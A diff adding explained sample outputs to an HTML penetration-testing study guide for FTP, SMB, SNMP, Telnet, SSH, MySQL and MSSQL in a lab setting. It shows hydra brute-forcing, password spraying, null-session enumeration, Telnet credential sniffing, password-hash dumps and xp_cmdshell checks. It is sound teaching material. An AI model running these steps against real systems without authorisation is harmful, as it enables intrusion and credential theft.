@@ -33,6 +33,8 @@
   h2 .num{color:var(--accent);margin-right:.35em}
   h2 .badge{font-family:"JetBrains Mono",Consolas,monospace;font-size:.72rem;font-weight:600;background:var(--accent-soft);color:var(--accent);border-radius:999px;padding:3px 10px;margin-left:10px;vertical-align:middle}
   h3{font-size:1.15rem;margin:1.6em 0 .3em}
+  h4{font-size:1rem;margin:1.4em 0 .2em;font-family:"JetBrains Mono",Consolas,monospace;color:var(--accent-dark)}
+  .muted{color:var(--muted);font-size:.92rem}
   p{margin:.55em 0}
   ul,ol{margin:.4em 0 .6em;padding-left:1.4em}
   li{margin:.15em 0}
@@ -192,6 +194,55 @@ ftp&gt; bye</code></pre>
   <tr><td><code>-t 4</code></td><td>4 parallel attempts (keep it low to avoid lockouts)</td></tr>
 </table>
 <p><b>Step 4:</b> read what you found. Credentials in files are often reused on other services (SSH, SMB, MySQL). Try them there.</p>
+
+<h3>Command outputs, explained</h3>
+<p class="muted">"Example" outputs show the usual format. Your output will differ by version and target.</p>
+
+<h4>nmap -sV -p21 --script ftp-anon,ftp-syst 10.129.42.253 (example)</h4>
+<pre><code>PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 3.0.3
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+|_drwxr-xr-x    2 ftp      ftp          4096 Feb 25 19:25 pub</code></pre>
+<ul>
+  <li><b>21/tcp open</b>: the FTP port is reachable.</li>
+  <li><b>vsftpd 3.0.3</b>: the server software and version. Search for known issues with this version.</li>
+  <li><b>Anonymous FTP login allowed (230)</b>: code 230 means "login successful".</li>
+  <li><b>drwxr-xr-x</b>: <code>d</code> = directory. The owner can read, write and enter. Everyone else can read and enter.</li>
+  <li><b>pub</b>: a folder that anonymous users can open.</li>
+</ul>
+
+<h4>ftp 10.129.42.253 (anonymous session, example)</h4>
+<pre><code>Connected to 10.129.42.253.
+220 (vsFTPd 3.0.3)
+Name (10.129.42.253:user): anonymous
+331 Please specify the password.
+Password:
+230 Login successful.
+ftp&gt; cd pub
+250 Directory successfully changed.
+ftp&gt; ls
+-rw-r--r--    1 ftp      ftp            18 Feb 25 19:25 login.txt
+ftp&gt; get login.txt
+226 Transfer complete.</code></pre>
+<ul>
+  <li><b>220</b>: the server is ready. <b>331</b>: it wants a password. <b>230</b>: logged in.</li>
+  <li><b>250</b>: the folder change worked. <b>226</b>: the download finished.</li>
+  <li><b>550</b> (not shown here) means denied or not found. You will see it when you try a folder you cannot access.</li>
+  <li><b>-rw-r--r--</b>: a file. <b>18</b> is its size in bytes.</li>
+</ul>
+
+<h4>hydra -L users.txt -P passwords.txt ftp://10.129.42.253 -t 4 (example)</h4>
+<pre><code>Hydra v9.5 starting
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 6 login tries (l:2/p:3)
+[DATA] attacking ftp://10.129.42.253:21/
+[21][ftp] host: 10.129.42.253   login: ftp   password: ftp
+1 of 1 target successfully completed, 1 valid password found</code></pre>
+<ul>
+  <li><b>[DATA] ... 6 login tries (l:2/p:3)</b>: 2 usernames times 3 passwords, so 6 attempts.</li>
+  <li><b>[21][ftp]</b>: port 21, service FTP.</li>
+  <li><b>login / password</b>: the valid pair that was found.</li>
+  <li><b>1 valid password found</b>: the attack is finished.</li>
+</ul>
 </section>
 
 <!-- ============================================================ -->
@@ -289,6 +340,104 @@ smb: \bob\&gt; exit</code></pre>
 
 <p><b>Step 5 (if you have a valid password): password spraying.</b> Try one password across many usernames instead of many passwords on one user. This avoids lockouts.</p>
 <pre><code><span class="p">user@lab:~$</span> nxc smb 10.129.42.253 -u users.txt -p 'Spring2026!' --continue-on-success</code></pre>
+
+<h3>Command outputs, explained</h3>
+<p class="muted">"Example" outputs show the usual format. Your output will differ by version and target.</p>
+
+<h4>nmap -p445 --script smb-protocols,smb2-security-mode,smb-vuln-ms17-010 10.129.42.253 (example)</h4>
+<pre><code>PORT    STATE SERVICE
+445/tcp open  microsoft-ds
+| smb-protocols:
+|   dialects:
+|     2:0:2
+|     2:1:0
+|_    3:1:1
+| smb2-security-mode:
+|   3:1:1:
+|_    Message signing enabled but not required
+| smb-vuln-ms17-010:
+|_  NOT VULNERABLE</code></pre>
+<ul>
+  <li><b>445/tcp open microsoft-ds</b>: SMB is reachable.</li>
+  <li><b>dialects 2:0:2, 2:1:0, 3:1:1</b>: the SMB versions offered. If you see <code>NT LM 0.12</code>, that is old SMBv1, which is a finding.</li>
+  <li><b>Message signing enabled but not required</b>: signing is optional, so relay attacks are possible.</li>
+  <li><b>NOT VULNERABLE</b>: the EternalBlue check failed, so this host is patched for MS17-010.</li>
+</ul>
+
+<h4>smbclient -N -L //10.129.42.253</h4>
+<pre><code>    Sharename       Type      Comment
+    ---------       ----      -------
+    print$          Disk      Printer Drivers
+    users           Disk
+    IPC$            IPC       IPC Service</code></pre>
+<ul>
+  <li><b>Sharename</b>: the name you connect to, as in <code>//host/users</code>.</li>
+  <li><b>Type Disk</b>: a normal folder share. <b>IPC</b> is the named-pipe channel for admin calls. It is not a file share.</li>
+  <li><b>Comment</b>: a description set by the admin. It often reveals the purpose ("backups", "scripts").</li>
+  <li><b>print$</b>: printer drivers, a default share on Windows.</li>
+</ul>
+
+<h4>nxc smb 10.129.42.253 -u '' -p '' --shares (example)</h4>
+<pre><code>SMB  10.129.42.253  445  SQL-01  [*] Windows 10.0 Build 17763 x64 (name:SQL-01) (signing:False) (SMBv1:False)
+SMB  10.129.42.253  445  SQL-01  [+] SQL-01\:
+SMB  10.129.42.253  445  SQL-01  Share    Permissions   Remark
+SMB  10.129.42.253  445  SQL-01  -----    -----------   ------
+SMB  10.129.42.253  445  SQL-01  users    READ
+SMB  10.129.42.253  445  SQL-01  IPC$                   Remote IPC</code></pre>
+<ul>
+  <li><b>[*]</b>: information. Here it shows the OS build and that signing is off.</li>
+  <li><b>[+]</b>: success. An empty user and password worked, so the null session is allowed.</li>
+  <li><b>READ</b>: you can read the <code>users</code> share without a password.</li>
+</ul>
+
+<h4>enum4linux-ng -A 10.129.42.253 (shortened example)</h4>
+<pre><code> ==========================================
+|    Users via RPC on 10.129.42.253        |
+ ==========================================
+ username: bob      rid: 0x3e8   (Standard)
+ username: alice    rid: 0x3e9   (Standard)
+
+ ==========================================
+|    Shares via RPC on 10.129.42.253       |
+ ==========================================
+ users    Disk
+ IPC$     IPC</code></pre>
+<ul>
+  <li><b>username / rid</b>: the account names and their Relative ID. The names are what you feed into password spraying.</li>
+  <li><b>(Standard)</b>: a normal user account, not a service account.</li>
+  <li><b>Shares</b>: the same share list as before, now together with the users.</li>
+</ul>
+
+<h4>smbclient -U bob //10.129.42.253/users (example)</h4>
+<pre><code>Password for [WORKGROUP\bob]:
+Try "help" to get a list of possible commands.
+smb: \&gt; ls
+  .                    D        0  Thu Feb 25 16:42:23 2021
+  ..                   D        0  Thu Feb 25 16:42:23 2021
+  bob                  D        0  Thu Feb 25 16:42:23 2021
+smb: \&gt; cd bob
+smb: \bob\&gt; get passwords.txt
+getting file \bob\passwords.txt of size 156 as passwords.txt</code></pre>
+<ul>
+  <li><b>Password for [WORKGROUP\bob]</b>: you are logging in as <code>bob</code> in the WORKGROUP domain.</li>
+  <li><b>D</b> = directory. <b>N</b> = normal file. The columns are name, flags, size and date.</li>
+  <li><b>smb: \&gt;</b>: the SMB shell prompt. The backslash is the root of the share.</li>
+  <li><b>getting file ... of size 156</b>: the download worked.</li>
+</ul>
+
+<h4>sudo mount -t cifs //10.129.42.253/users /mnt/smb -o username=bob, then ls /mnt/smb (example)</h4>
+<pre><code>user@lab:~$ ls /mnt/smb
+bob</code></pre>
+<p>A successful <code>mount</code> prints nothing. The share now works like a local folder, so <code>ls</code>, <code>cat</code> and <code>grep</code> all work on it. Unmount it with <code>sudo umount /mnt/smb</code>.</p>
+
+<h4>nxc smb 10.129.42.253 -u users.txt -p 'Spring2026!' --continue-on-success (example)</h4>
+<pre><code>SMB  10.129.42.253  445  SQL-01  [-] SQL-01\alice:Spring2026! STATUS_LOGON_FAILURE
+SMB  10.129.42.253  445  SQL-01  [+] SQL-01\bob:Spring2026!</code></pre>
+<ul>
+  <li><b>[-] STATUS_LOGON_FAILURE</b>: that username and password pair is wrong.</li>
+  <li><b>[+]</b>: a valid login. With an admin account you would also see <code>(Pwn3d!)</code>.</li>
+  <li><b>--continue-on-success</b>: keep testing the other users after a hit.</li>
+</ul>
 </section>
 
 <!-- ============================================================ -->
@@ -424,6 +573,107 @@ iso.3.6.1.2.1.6.13.1.3.0.0.0.0.3306.0.0.0.0.0 = INTEGER: 3306</code></pre>
 <div class="note"><span class="lbl">How to fix it (defender view)</span>Use SNMPv3 with authentication, change <code>public</code>/<code>private</code>, make it read-only, limit access to management IPs with ACLs and firewalls, and never put secrets in process arguments.</div>
 </section>
 
+<section class="point">
+<h3><span class="n">6</span>Dangerous settings (simple version)</h3>
+<p>These lines go in the SNMP config file (<code>/etc/snmp/snmpd.conf</code>). They are the setups that make SNMP dangerous.</p>
+<p><b>ro</b> = read only &nbsp;·&nbsp; <b>rw</b> = read and write &nbsp;·&nbsp; <b>noauth</b> = no password</p>
+<table>
+  <tr><th>Setting</th><th>What it means</th><th>Risk</th></tr>
+  <tr><td><code>rwuser noauth</code></td><td>Full access to the whole OID tree <b>without a password</b></td><td>Anyone who can reach UDP 161 can read and change the device</td></tr>
+  <tr><td><code>rwcommunity &lt;community string&gt; &lt;IPv4 address&gt;</code></td><td>Read and write access with that community string, from that IPv4 address</td><td>The string is the password. If it is weak or known, anyone from that address can change settings. Example: <code>rwcommunity s3cret 10.129.42.10</code></td></tr>
+  <tr><td><code>rwcommunity6 &lt;community string&gt; &lt;IPv6 address&gt;</code></td><td>The same as <code>rwcommunity</code>, but for IPv6</td><td>The same risk over IPv6. Often forgotten, so it stays open</td></tr>
+</table>
+<div class="tip"><span class="lbl">Simple rule</span>If a setting says <b>rw</b>, an attacker can change things, not only read them. If it says <b>noauth</b>, no password is needed.</div>
+<div class="note"><span class="lbl">Safe version</span>Use <code>rocommunity</code> (read only) with a strong string and one trusted IP, or SNMPv3 with a user name and password.</div>
+</section>
+
+<section class="point">
+<h3>Command outputs, explained</h3>
+<p class="muted">"Example" outputs show the usual format. Your output will differ by version and target. The <code>snmpwalk</code> lines come from the real dump above.</p>
+
+<h4>sudo nmap -sU -p161 --script snmp-info 10.129.42.253 (example)</h4>
+<pre><code>PORT    STATE SERVICE
+161/udp open  snmp
+| snmp-info:
+|   enterprise: net-snmp (8072)
+|   engineIDFormat: unknown
+|   snmpEngineBoots: 2
+|_  snmpEngineTime: 2m26s</code></pre>
+<ul>
+  <li><b>161/udp open</b>: SNMP answers, so the service is there.</li>
+  <li><b>enterprise: net-snmp</b>: the software is Net-SNMP, the common SNMP daemon on Linux.</li>
+  <li><b>snmpEngineBoots / snmpEngineTime</b>: how many times and for how long the SNMP engine has run.</li>
+</ul>
+
+<h4>onesixtyone -c community.txt 10.129.42.253 (example)</h4>
+<pre><code>Scanning 1 hosts, 2 communities
+10.129.42.253 [public] Linux NIX02 5.4.0-90-generic #101-Ubuntu SMP ...</code></pre>
+<ul>
+  <li><b>Scanning 1 hosts, 2 communities</b>: how many targets and strings it tested.</li>
+  <li><b>[public]</b>: the working community string. The text after it is the system description, so the string gives at least read access.</li>
+</ul>
+
+<h4>snmpwalk -v1 -c public 10.129.42.195 1.3.6.1.2.1.1 (system group, real output)</h4>
+<pre><code>iso.3.6.1.2.1.1.1.0 = STRING: "Linux NIX02 5.4.0-90-generic #101-Ubuntu SMP Fri Oct 15 20:00:55 UTC 2021 x86_64"
+iso.3.6.1.2.1.1.2.0 = OID: iso.3.6.1.4.1.8072.3.2.10
+iso.3.6.1.2.1.1.3.0 = Timeticks: (14675) 0:02:26.75
+iso.3.6.1.2.1.1.4.0 = STRING: "devadmin &lt;devadmin@...&gt;"
+iso.3.6.1.2.1.1.5.0 = STRING: "NIX02"
+iso.3.6.1.2.1.1.6.0 = STRING: "InFreight SNMP v0.91"
+iso.3.6.1.2.1.1.7.0 = INTEGER: 72</code></pre>
+<ul>
+  <li><b>1.1.0 sysDescr</b>: OS, kernel version and build date. Search this for known bugs.</li>
+  <li><b>1.2.0 sysObjectID</b>: the vendor ID. <code>8072</code> is Net-SNMP.</li>
+  <li><b>1.3.0 sysUpTime</b>: <code>(14675)</code> is in hundredths of a second, so 146.75 seconds, the same as <code>0:02:26.75</code>.</li>
+  <li><b>1.4.0 sysContact</b>: the admin's name or email. A username to target.</li>
+  <li><b>1.5.0 sysName</b>: the hostname.</li>
+  <li><b>1.6.0 sysLocation</b>: the location field. Here it holds a software string instead.</li>
+  <li><b>1.7.0 sysServices</b>: a number describing the services the host offers. 72 is typical for a server.</li>
+</ul>
+
+<h4>snmpwalk -v1 -c public 10.129.42.195 1.3.6.1.2.1.6.13 (listening ports, real output, shortened)</h4>
+<pre><code>iso.3.6.1.2.1.6.13.1.1.0.0.0.0.22.0.0.0.0.0 = INTEGER: 2
+iso.3.6.1.2.1.6.13.1.1.0.0.0.0.25.0.0.0.0.0 = INTEGER: 2
+iso.3.6.1.2.1.6.13.1.1.0.0.0.0.3306.0.0.0.0.0 = INTEGER: 2
+iso.3.6.1.2.1.6.13.1.3.0.0.0.0.3306.0.0.0.0.0 = INTEGER: 3306</code></pre>
+<ul>
+  <li><b>.1.1 = state</b>: <code>2</code> means LISTEN.</li>
+  <li><b>.1.3 = port</b>: the port number, here 3306 (MySQL).</li>
+  <li><b>0.0.0.0</b> in the index: the service listens on every network card.</li>
+</ul>
+
+<h4>snmpwalk -v1 -c public 10.129.42.195 1.3.6.1.2.1.4.20 (IP addresses, real output)</h4>
+<pre><code>iso.3.6.1.2.1.4.20.1.1.10.129.42.195 = IpAddress: 10.129.42.195
+iso.3.6.1.2.1.4.20.1.1.127.0.0.1 = IpAddress: 127.0.0.1
+iso.3.6.1.2.1.4.20.1.3.10.129.42.195 = IpAddress: 255.255.0.0</code></pre>
+<ul>
+  <li><b>10.129.42.195</b>: the machine's real address.</li>
+  <li><b>127.0.0.1</b>: loopback, the machine talking to itself.</li>
+  <li><b>255.255.0.0</b>: the subnet mask (/16), so the local network has about 65,000 addresses.</li>
+</ul>
+
+<h4>snmpwalk -v1 -c public 10.129.42.195 1.3.6.1.2.1.25.4.2.1.2 (running programs)</h4>
+<p>This box returned no entries for this OID. Its program information sits in the host-resources branch (<code>1.3.6.1.2.1.25</code>), as shown in the dump above. Other servers may return a list here, such as <code>sshd</code> or <code>mysqld</code>.</p>
+
+<h4>snmpwalk -v1 -c public 10.129.42.195 | grep -i "pass" (search)</h4>
+<p>On this dump, no lines matched. <code>grep</code> prints only the lines that contain the search word, so no output means no match. On other devices, a match can show a password inside a process argument.</p>
+
+<h4>snmp-check 10.129.42.195 -c public (example layout)</h4>
+<pre><code>[*] System information:
+  Hostname    : NIX02
+  Description : Linux NIX02 5.4.0-90-generic x86_64
+  Contact     : devadmin &lt;devadmin@...&gt;
+  Location    : InFreight SNMP v0.91
+  Uptime      : 0 days, 0 hours, 2 minutes
+[*] Network interfaces:
+  lo, VMware VMXNET3 Ethernet Controller
+[*] Network IP:
+  10.129.42.195   255.255.0.0</code></pre>
+<ul>
+  <li>Same data as the raw dump, but grouped into readable sections. Use it to skim quickly, then use <code>snmpwalk</code> for details.</li>
+</ul>
+</section>
+
 <!-- ============================================================ -->
 <h2 id="telnet"><span class="num">04</span>Telnet <span class="badge">TCP 23</span></h2>
 
@@ -482,6 +732,65 @@ Password: <span class="c"># try vendor defaults first</span></code></pre>
   <tr><td><code>-A</code></td><td>Print packet contents as ASCII text</td></tr>
   <tr><td><code>'port 23'</code></td><td>Only Telnet traffic</td></tr>
 </table>
+
+<h3>Command outputs, explained</h3>
+<p class="muted">"Example" outputs show the usual format. Your output will differ by version and target.</p>
+
+<h4>nmap -sV -p23 10.129.42.10 (example)</h4>
+<pre><code>PORT   STATE SERVICE VERSION
+23/tcp open  telnet  Linux telnetd</code></pre>
+<ul>
+  <li><b>23/tcp open</b>: Telnet is reachable.</li>
+  <li><b>Linux telnetd</b>: a Telnet daemon running on Linux. It is a finding in itself.</li>
+</ul>
+
+<h4>nc -nv 10.129.42.10 23 (example)</h4>
+<pre><code>(UNKNOWN) [10.129.42.10] 23 (telnet) open
+Ubuntu 18.04.6 LTS
+lab login:</code></pre>
+<ul>
+  <li><b>open</b>: the port accepted the connection.</li>
+  <li><b>Ubuntu 18.04.6 LTS</b>: the banner. It reveals the OS and version before you log in.</li>
+  <li><b>login:</b>: the server is waiting for a user name. Everything you type from here is sent in plaintext.</li>
+</ul>
+
+<h4>telnet 10.129.42.10 23 (example)</h4>
+<pre><code>Trying 10.129.42.10...
+Connected to 10.129.42.10.
+Escape character is '^]'.
+Ubuntu 18.04.6 LTS
+lab login: admin
+Password:
+Last login: Mon Nov 30 10:00:00 from 10.10.14.2
+admin@lab:~$</code></pre>
+<ul>
+  <li><b>Connected</b>: the TCP connection works.</li>
+  <li><b>Escape character '^]'</b>: press <span class="kbd">Ctrl</span> + <span class="kbd">]</span>, then type <code>quit</code> to leave the Telnet session.</li>
+  <li><b>Password:</b>: the password is not shown as you type, but it is still sent in plaintext.</li>
+  <li><b>$ prompt</b> (<code>admin@lab:~$</code>): you are logged in.</li>
+</ul>
+
+<h4>hydra -l admin -P passwords.txt telnet://10.129.42.10 -t 4 (example)</h4>
+<pre><code>[DATA] max 4 tasks per 1 server, overall 4 tasks, 4 login tries (l:1/p:4)
+[23][telnet] host: 10.129.42.10   login: admin   password: admin
+1 of 1 target successfully completed, 1 valid password found</code></pre>
+<ul>
+  <li><b>l:1/p:4</b>: one username, four passwords, so four attempts.</li>
+  <li><b>[23][telnet] ... login / password</b>: a valid pair. This is the default-credential risk from the misconfiguration list.</li>
+</ul>
+
+<h4>sudo tcpdump -i tun0 -A 'port 23' (example)</h4>
+<pre><code>listening on tun0, link-type RAW (Raw IP), snapshot length 262144 bytes
+10:02:11.123456 IP 10.10.14.2.51234 &gt; 10.129.42.10.23: Flags [P.], length 5
+.....admin
+10:02:14.654321 IP 10.10.14.2.51234 &gt; 10.129.42.10.23: Flags [P.], length 9
+.....secret123</code></pre>
+<ul>
+  <li><b>listening on tun0</b>: the capture is running on the lab VPN interface.</li>
+  <li><b>10.10.14.2.51234 &gt; 10.129.42.10.23</b>: the source sends to the Telnet port 23 on the target.</li>
+  <li><b>Flags [P.]</b>: a packet carrying data.</li>
+  <li><b>-A</b> prints the payload as text. The username and password appear in plain sight. That is why Telnet is unsafe.</li>
+</ul>
 </section>
 
 <!-- ============================================================ -->
@@ -544,6 +853,73 @@ Password: <span class="c"># try vendor defaults first</span></code></pre>
 <p><b>Step 4: check your access once inside.</b></p>
 <pre><code><span class="p">bob@lab:~$</span> id          <span class="c"># who am I, which groups?</span>
 <span class="p">bob@lab:~$</span> sudo -l      <span class="c"># which commands can I run as root?</span></code></pre>
+
+<h3>Command outputs, explained</h3>
+<p class="muted">"Example" outputs show the usual format. Your output will differ by version and target.</p>
+
+<h4>nmap -sV -p22 --script ssh-auth-methods 10.129.42.10 (example)</h4>
+<pre><code>PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 (Ubuntu Linux; protocol 2.0)
+| ssh-auth-methods:
+|   Supported authentication methods:
+|     publickey
+|_    password</code></pre>
+<ul>
+  <li><b>OpenSSH 8.2p1 Ubuntu</b>: the SSH software, version and OS. Check it for known issues.</li>
+  <li><b>publickey</b>: key login is allowed (the safe option).</li>
+  <li><b>password</b>: password login is also allowed. This is what makes brute-forcing possible.</li>
+</ul>
+
+<h4>ssh-audit 10.129.42.10 (example, shortened)</h4>
+<pre><code># general
+(gen) banner: SSH-2.0-OpenSSH_8.2p1 Ubuntu-4ubuntu0.5
+(gen) software: OpenSSH 8.2p1
+# key exchange algorithms
+(kex) diffie-hellman-group1-sha1 -- [fail] using broken SHA-1
+# encryption algorithms
+(enc) aes128-cbc -- [fail] CBC mode is weak</code></pre>
+<ul>
+  <li><b>(gen)</b>: general facts: the banner and the software version.</li>
+  <li><b>(kex)</b> / <b>(enc)</b>: the key-exchange and encryption algorithms the server offers.</li>
+  <li><b>[fail]</b>: a weak algorithm that should be removed. <b>[warn]</b> is a lesser issue. <b>[info]</b> is good.</li>
+</ul>
+
+<h4>hydra -l bob -P passwords.txt ssh://10.129.42.10 -t 4 (example)</h4>
+<pre><code>[22][ssh] host: 10.129.42.10   login: bob   password: Welcome1
+1 of 1 target successfully completed, 1 valid password found</code></pre>
+<ul>
+  <li><b>[22][ssh]</b>: port 22, service SSH.</li>
+  <li><b>login: bob password: Welcome1</b>: a working pair. Log in with it and check what access you have.</li>
+</ul>
+
+<h4>ssh -i id_rsa bob@10.129.42.10 (wrong permissions, then fixed)</h4>
+<pre><code>@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+@         WARNING: UNPROTECTED PRIVATE KEY FILE!          @
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+Permissions 0644 for 'id_rsa' are too open.
+bob@10.129.42.10: Permission denied (publickey).</code></pre>
+<p>After <code>chmod 600 id_rsa</code>, the same command works:</p>
+<pre><code>Welcome to Ubuntu 20.04.2 LTS
+bob@lab:~$</code></pre>
+<ul>
+  <li><b>WARNING: UNPROTECTED PRIVATE KEY FILE</b>: SSH refuses keys that other users can read.</li>
+  <li><b>0644</b>: other users can read the key. <b>600</b> means only the owner can read and write it.</li>
+  <li><b>Permission denied (publickey)</b>: the server did not accept the key. Fix the permissions first.</li>
+  <li><b>bob@lab:~$</b>: you are logged in.</li>
+</ul>
+
+<h4>id and sudo -l (example)</h4>
+<pre><code>bob@lab:~$ id
+uid=1001(bob) gid=1001(bob) groups=1001(bob),27(sudo)
+bob@lab:~$ sudo -l
+User bob may run the following commands on lab:
+    (ALL : ALL) NOPASSWD: /usr/bin/vim</code></pre>
+<ul>
+  <li><b>uid / gid</b>: your user ID and main group. <b>1001</b> is a normal user.</li>
+  <li><b>groups=...27(sudo)</b>: group 27 is <code>sudo</code>, so this user can use sudo.</li>
+  <li><b>(ALL : ALL)</b>: the user may run the command as any user, including root.</li>
+  <li><b>NOPASSWD</b>: no password is asked for sudo. A risk if the command can be abused. Check the command on GTFOBins.</li>
+</ul>
 </section>
 
 <!-- ============================================================ -->
@@ -650,6 +1026,87 @@ mysql&gt; <span class="p">use webapp;</span>
 mysql&gt; <span class="p">show tables;</span>
 mysql&gt; <span class="p">show columns from users;</span>
 mysql&gt; <span class="p">select * from users where username = "bob";</span></code></pre>
+
+<h3>Command outputs, explained</h3>
+<p class="muted">"Example" outputs show the usual format. The data shown is made up for teaching.</p>
+
+<h4>nmap -sV -p3306 --script mysql-info,mysql-empty-password 10.129.42.10 (example)</h4>
+<pre><code>PORT     STATE SERVICE VERSION
+3306/tcp open  mysql   MySQL 8.0.27-0ubuntu0.20.04.1
+| mysql-info:
+|   Protocol: 10
+|   Version: 8.0.27-0ubuntu0.20.04.1
+|   Status: Autocommit
+|_  Auth Plugin Name: caching_sha2_password
+| mysql-empty-password:
+|_  root account has empty password</code></pre>
+<ul>
+  <li><b>3306/tcp open mysql</b>: the MySQL port is reachable from your machine.</li>
+  <li><b>Version 8.0.27</b>: the exact version. Look for CVEs that affect it.</li>
+  <li><b>Auth Plugin Name</b>: how passwords are checked. <code>caching_sha2_password</code> is the modern default.</li>
+  <li><b>root account has empty password</b>: the most serious line. Log in right away.</li>
+</ul>
+
+<h4>mysql -h 10.129.42.10 -u root (empty password, example)</h4>
+<pre><code>Welcome to the MySQL monitor.  Commands end with ; or \g.
+Your MySQL connection id is 9
+Server version: 8.0.27-0ubuntu0.20.04.1 (Ubuntu)
+
+mysql&gt;</code></pre>
+<ul>
+  <li><b>Welcome to the MySQL monitor</b>: you are connected and logged in.</li>
+  <li><b>connection id</b>: the ID of your session on the server.</li>
+  <li><b>mysql&gt;</b>: the prompt. Commands end with <code>;</code>.</li>
+</ul>
+
+<h4>show databases; (example)</h4>
+<pre><code>+--------------------+
+| Database           |
++--------------------+
+| information_schema |
+| mysql              |
+| performance_schema |
+| sys                |
+| webapp             |
++--------------------+</code></pre>
+<ul>
+  <li><b>information_schema, mysql, performance_schema, sys</b>: built-in MySQL databases. They hold server metadata and accounts.</li>
+  <li><b>webapp</b>: a custom database made by someone for an application. This is the one to look at first.</li>
+</ul>
+
+<h4>use webapp; and show tables; (example)</h4>
+<pre><code>Database changed
++------------------+
+| Tables_in_webapp |
++------------------+
+| posts            |
+| users            |
++------------------+</code></pre>
+<ul>
+  <li><b>Database changed</b>: <code>use</code> worked and you are now inside <code>webapp</code>.</li>
+  <li><b>Tables_in_webapp</b>: the tables in that database. <b>users</b> is usually where accounts are stored.</li>
+</ul>
+
+<h4>select * from users limit 5; (example, fake data)</h4>
+<pre><code>+----+----------+----------------------------------+
+| id | username | password                         |
++----+----------+----------------------------------+
+|  1 | admin    | 5f4dcc3b5aa765d61d8327deb882cf99 |
+|  2 | bob      | e10adc3949ba59abbe56e057f20f883e |
++----+----------+----------------------------------+</code></pre>
+<ul>
+  <li><b>Columns</b> (id, username, password): the headers. Each line below is one row.</li>
+  <li><b>32 hex characters</b>: this is an MD5 hash, not plain text. MD5 is weak and can be cracked quickly. Good apps use bcrypt or Argon2.</li>
+  <li><b>limit 5</b>: only the first 5 rows, so you do not flood the screen.</li>
+</ul>
+
+<h4>hydra -l root -P passwords.txt mysql://10.129.42.10 -t 4 (example)</h4>
+<pre><code>[3306][mysql] host: 10.129.42.10   login: root   password: toor
+1 of 1 target successfully completed, 1 valid password found</code></pre>
+<ul>
+  <li><b>[3306][mysql]</b>: port 3306, service MySQL.</li>
+  <li><b>login: root password: toor</b>: a valid pair. Repeated, reused passwords are the usual cause.</li>
+</ul>
 </section>
 
 <!-- ============================================================ -->
@@ -659,6 +1116,17 @@ mysql&gt; <span class="p">select * from users where username = "bob";</span></co
 <h3><span class="n">1</span>What is MSSQL?</h3>
 <p><b>MSSQL (Microsoft SQL Server)</b> is Microsoft's relational database. It supports two login types: <b>Windows accounts</b> (domain users) and <b>SQL logins</b> (its own usernames). The built-in super-admin SQL login is called <b>sa</b>.</p>
 <p><b>UDP 1434</b> is the SQL Browser service. It tells clients which port each database instance uses.</p>
+
+<h3>MSSQL system databases (simplified)</h3>
+<p>Every SQL Server has five built-in system databases. They describe the server, so they are a good place to look first.</p>
+<table>
+  <tr><th>Database</th><th>What it is for</th><th>Why it matters</th></tr>
+  <tr><td><code>master</code></td><td>Server-wide settings, logins and configuration</td><td>The main database of the instance. Full access here means full control</td></tr>
+  <tr><td><code>model</code></td><td>Template for every new database</td><td>Any change here appears in every database created afterwards</td></tr>
+  <tr><td><code>msdb</code></td><td>SQL Server Agent jobs and alerts</td><td>Scheduled jobs can run commands. Check them</td></tr>
+  <tr><td><code>tempdb</code></td><td>Temporary data</td><td>Cleared on restart. Rarely useful to an attacker</td></tr>
+  <tr><td><code>resource</code></td><td>Read-only built-in system objects</td><td>Cannot be changed. Holds SQL Server's own code</td></tr>
+</table>
 </section>
 
 <section class="point">
@@ -719,6 +1187,130 @@ SQL&gt; <span class="p">EXEC xp_cmdshell 'whoami';</span>        <span class="c"
   <tr><td><code>EXEC xp_cmdshell 'cmd'</code></td><td>Runs an OS command on the server</td></tr>
 </table>
 <div class="note"><span class="lbl">The lesson</span>One weak <code>sa</code> password becomes a database admin, which becomes an OS shell. Each small misconfiguration chains into the next.</div>
+
+<h3>Full script scan, explained</h3>
+<p>This is the scan we run to check the SQL Server in one go. Every script is a small check that the Nmap Scripting Engine (NSE) runs for us.</p>
+<pre><code>user@lab:~$ sudo nmap --script ms-sql-info,ms-sql-empty-password,ms-sql-xp-cmdshell,ms-sql-config,ms-sql-ntlm-info,ms-sql-tables,ms-sql-hasdbaccess,ms-sql-dac,ms-sql-dump-hashes --script-args mssql.instance-port=1433,mssql.username=sa,mssql.password=,mssql.instance-name=MSSQLSERVER -sV -p 1433 10.129.201.248
+
+Starting Nmap 7.91 ( https://nmap.org ) at 2021-11-08 09:40 EST
+Nmap scan report for 10.129.201.248
+Host is up (0.15s latency).
+
+PORT     STATE SERVICE  VERSION
+1433/tcp open  ms-sql-s Microsoft SQL Server 2019 15.00.2000.00; RTM
+| ms-sql-ntlm-info:
+|   Target_Name: SQL-01
+|   NetBIOS_Domain_Name: SQL-01
+|   NetBIOS_Computer_Name: SQL-01
+|   DNS_Domain_Name: SQL-01
+|   DNS_Computer_Name: SQL-01
+|_  Product_Version: 10.0.17763
+
+Host script results:
+| ms-sql-dac:
+|_  Instance: MSSQLSERVER; DAC port: 1434 (connection failed)
+| ms-sql-info:
+|   Windows server name: SQL-01
+|   10.129.201.248\MSSQLSERVER:
+|     Instance name: MSSQLSERVER
+|     Version:
+|       name: Microsoft SQL Server 2019 RTM
+|       number: 15.00.2000.00
+|       Product: Microsoft SQL Server 2019
+|       Service pack level: RTM
+|       Post-SP patches applied: false
+|     TCP port: 1433
+|     Named pipe: \\10.129.201.248\pipe\sql\query
+|_    Clustered: false
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 8.52 seconds</code></pre>
+
+<h4>What the output tells you</h4>
+<table>
+  <tr><th>Line</th><th>Simple meaning</th></tr>
+  <tr><td><code>1433/tcp open ms-sql-s</code></td><td>SQL Server is listening on its default port, 1433.</td></tr>
+  <tr><td><code>Microsoft SQL Server 2019 15.00.2000.00; RTM</code></td><td>The version. <b>RTM</b> means "released to manufacturing", the original release with no service packs.</td></tr>
